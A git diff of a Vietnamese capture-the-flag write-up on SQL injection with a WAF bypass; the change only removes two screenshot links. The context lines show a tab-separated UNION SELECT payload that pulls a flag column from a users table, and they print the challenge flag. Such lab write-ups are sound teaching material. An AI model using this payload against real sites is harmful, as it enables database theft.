@@ -8,9 +8,6 @@
 
 Kiểm thử bằng việc nhập `'` vào ô tìm kiếm thì thấy xuất hiện lỗi cú pháp
 
-<img width="927" height="272" alt="image" src="https://github.com/user-attachments/assets/87cd82e7-a2a7-4334-aa57-42bd4a358c81" />
-
-
 ⟹ Trang web có lỗ hỏng **SQL Injection**
 
 Giải nén file `sqli_bypass_waf.tar` bằng lệnh
@@ -51,9 +48,6 @@ Thử thay cột flag với từng cột trong payload để kiểm tra cột n�
 ```
 '	union	select	null,null,null,flag	from	users--
 ```
-
-<img width="965" height="362" alt="image" src="https://github.com/user-attachments/assets/a30bbffa-f69a-4ebc-87bb-260cf018f728" />
-
 ## Flag
 ```
 W1{i_miss_kaori}
